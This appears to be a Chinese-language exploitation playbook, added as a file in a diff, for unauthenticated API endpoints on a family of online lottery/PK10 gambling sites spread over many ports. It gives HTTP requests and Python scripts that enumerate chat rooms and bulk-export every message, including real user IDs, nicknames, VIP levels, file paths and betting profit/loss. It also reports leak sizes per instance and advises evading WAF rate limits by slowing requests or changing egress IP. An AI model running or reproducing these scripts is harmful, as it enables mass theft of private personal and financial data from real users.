@@ -1,0 +1,105 @@
+# NewPk10 Api.Aspx 匿名聊天/榜单/赔率全量导出
+
+## 前置条件
+- 可达目标 https://<HOST>:<PORT>（同模板实例常见端口：8123/8124/8125/8126/8161/8163/8166/8169/8175/8183/8443，同 IP 多品牌错开）
+- TLS 为纯 IP 证书：curl 加 -k，python requests 用 verify=False
+- 不需要任何 Cid / Cookie / UA-Binding，只需普通浏览器 UA + Referer: https://<HOST>:<PORT>/NewPk10/
+- 请求间隔 >=3s，避免触发频率封禁
+
+## 请求与判据
+
+### 1) 匿名枚举房间（GetChatList）
+GET /NewPk10/Api.Aspx?ac=GetChatList HTTP/1.1
+Host: <HOST>:<PORT>
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36
+Referer: https://<HOST>:<PORT>/NewPk10/
+
+期望 200，返回 JSON 数组，例如：
+[{"RoomId":1,"Title":"<品牌>聊天室","RoomInfo":"...","InPassWord":false,"LotteryIds":"280"},
+ {"RoomId":2,"Title":"<品牌>跟投计划群"}]
+
+### 2) 匿名读取全量聊天（GetChatRoom，核心泄露点）
+GET /NewPk10/Api.Aspx?ac=GetChatRoom&RoomId=1&Page=1 HTTP/1.1
+Host: <HOST>:<PORT>
+
+期望 200：
+{"ServerTime":"...","Total":74163,"ToPage":1,"MaxPage":4945,
+ "data":[{"id":2066951,"TypeId":3,"UserId":676809,"UserNick":"<昵称>",
+          "VipLevelName":"Vip(10)","Avatar":"...","ChatText":"...","FilePath":"...","AddTime":"...",
+          "OrderData":"{...BetTotal/AwardTotal/Profit...}"}]}
+
+- Total/MaxPage 用于翻页：Page=1..MaxPage 即可批量导出验证
+- 每条含真实 UserId、昵称、VIP 等级、头像、聊天正文、上传文件路径
+- 分享战绩的消息里带 OrderData（BetTotal/AwardTotal/Profit = 真实投注/派奖/盈亏）
+- 换 RoomId=2、3... 遍历其它房间，累加 Total
+
+实测规模参考（同一套模板、不同品牌与端口实例，全部匿名可读）：
+| 实例端口 | 房间/Total 明细 | 合计 |
+|---|---|---|
+| 8443 | 6 房：7956/19181/19175/38049/89278/72502 | 246,141 |
+| 8123 | 2 房已核 | 167,436 |
+| 8124 | 20494 + 545 | 21,039 |
+| 8125 | — | 11,428 |
+| 8126 | — | 见主条目 |
+| 8161 | — | 21,038 |
+| 8163 | 8129 + 3300 | 11,429 |
+| 8166 | 20165 + 2407 | 22,572 |
+| 8169 | 74163 + 93278（MaxPage 4945/…） | 167,441 |
+| 8175 | 12197 + 17 | 12,214 |
+| 8183 | 8129 + 3300 | 11,429 |
+
+### 3) 匿名红包榜（GetHomeLuckyRank）
+GET /NewPk10/Api.Aspx?ac=GetHomeLuckyRank HTTP/1.1
+Host: <HOST>:<PORT>
+
+期望 200：{"Total":50,"data":[{"rank":1,"usernameMask":"<a>***<b>","hongbaoType":"运气红包","amount":40527.1,...}]}
+
+### 4) 匿名实时赔率/限额（GetGameLobby）
+GET /NewPk10/Api.Aspx?ac=GetGameLobby HTTP/1.1
+Host: <HOST>:<PORT>
+
+期望 200（约 40KB+）：
+[{"LotteryId":340,"Status":true,"GameTitle":"<彩种名>","BetId":66374677,"KaiTime":"..."}...]
+
+## 判据
+- 上述 ac 在不带任何 Cid/Cookie 时返回 200 且 data 非空
+- Total 与 MaxPage、翻页内容自洽
+- GetChatRoom 的 data 中出现真实 UserId / UserNick / VipLevelName / OrderData
+
+## 失败常见原因（证伪条件）
+- 目标已加鉴权：返回 302 / 登录提示 / 空 data → 本结论不成立
+- 端口/前缀不对：NewPk10 首字母大写，Api.Aspx 后缀大小写敏感
+- WAF 按频率封：降速到 >=3~5s，或换出口 IP 重试
+
+## 多端口批量定性骨架（python）
+import time, requests
+requests.packages.urllib3.disable_warnings()
+UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36"
+for port in ["8123","8124","8125","8126","8161","8163","8166","8169","8175","8183","8443"]:
+    B = f"https://<HOST>:{port}/NewPk10/Api.Aspx"
+    h = {"User-Agent": UA, "Referer": f"https://<HOST>:{port}/NewPk10/"}
+    r = requests.get(B, params={"ac":"GetChatList"}, headers=h, verify=False, timeout=15)
+    print(port, r.status_code, len(r.text)); time.sleep(3.2)
+
+## 导出脚本骨架（python）
+import time, json, requests
+requests.packages.urllib3.disable_warnings()
+B = "https://<HOST>:<PORT>/NewPk10/Api.Aspx"
+UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36"
+S = requests.Session(); S.headers["User-Agent"] = UA
+S.headers["Referer"] = "https://<HOST>:<PORT>/NewPk10/"
+
+rooms = S.get(B, params={"ac": "GetChatList"}, verify=False, timeout=15).json()
+out = []
+for r in rooms:
+    rid = r["RoomId"]
+    p, rows = 1, []
+    while True:
+        j = S.get(B, params={"ac": "GetChatRoom", "RoomId": rid, "Page": p},
+                  verify=False, timeout=15).json()
+        rows += j.get("data", [])
+        if p >= int(j.get("MaxPage", 1)): break
+        p += 1; time.sleep(3)
+    print("RoomId", rid, "rows", len(rows))
+    out += rows
+json.dump(out, open("chat_all.json", "w"), ensure_ascii=False)
